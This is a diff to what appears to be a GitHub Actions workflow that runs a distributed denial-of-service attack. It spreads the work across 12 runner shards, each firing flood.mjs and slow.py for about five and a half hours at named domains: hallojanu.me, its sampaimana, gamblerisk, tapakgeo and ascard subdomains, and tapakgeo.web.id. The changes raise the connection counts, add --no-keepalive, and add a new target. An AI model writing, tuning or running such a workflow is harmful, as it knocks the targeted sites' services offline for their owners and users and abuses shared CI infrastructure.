@@ -10,9 +10,9 @@ jobs:
     runs-on: ubuntu-latest
     timeout-minutes: 355
     strategy:
-      max-parallel: 10
+      max-parallel: 12
       matrix:
-        shard: [1, 2, 3, 4, 5, 6, 7, 8]
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12]
     steps:
       - uses: actions/checkout@v4
       - uses: actions/setup-node@v4
@@ -23,13 +23,14 @@ jobs:
           echo "runner ip: $(curl -s https://api.ipify.org)"
       - name: hammer all hostnames
         run: |
-          node flood.mjs https://hallojanu.me/ -c 1500 -z 19800 &
-          node flood.mjs https://hallojanu.me/api/health -c 800 -z 19800 &
-          node flood.mjs https://sampaimana.hallojanu.me/ -c 800 -z 19800 &
-          node flood.mjs https://sampaimana.hallojanu.me/api/health -c 500 -z 19800 &
-          node flood.mjs https://gamblerisk.hallojanu.me/ -c 800 -z 19800 &
-          node flood.mjs https://tapakgeo.hallojanu.me/ -c 500 -z 19800 &
-          node flood.mjs https://ascard.hallojanu.me/ -c 400 -z 19800 &
-          python3 slow.py https://hallojanu.me/ -c 2000 &
-          python3 slow.py https://sampaimana.hallojanu.me/ -c 1000 &
+          node flood.mjs https://hallojanu.me/ -c 3000 -z 19800 --no-keepalive &
+          node flood.mjs https://hallojanu.me/api/health -c 2000 -z 19800 --no-keepalive &
+          node flood.mjs https://sampaimana.hallojanu.me/ -c 2000 -z 19800 --no-keepalive &
+          node flood.mjs https://sampaimana.hallojanu.me/api/health -c 1200 -z 19800 --no-keepalive &
+          node flood.mjs https://gamblerisk.hallojanu.me/ -c 1500 -z 19800 --no-keepalive &
+          node flood.mjs https://tapakgeo.hallojanu.me/ -c 1200 -z 19800 --no-keepalive &
+          node flood.mjs https://ascard.hallojanu.me/ -c 1000 -z 19800 --no-keepalive &
+          python3 slow.py https://hallojanu.me/ -c 4000 &
+          python3 slow.py https://sampaimana.hallojanu.me/ -c 2500 &
+          python3 slow.py https://tapakgeo.web.id/ -c 1500 &
           wait
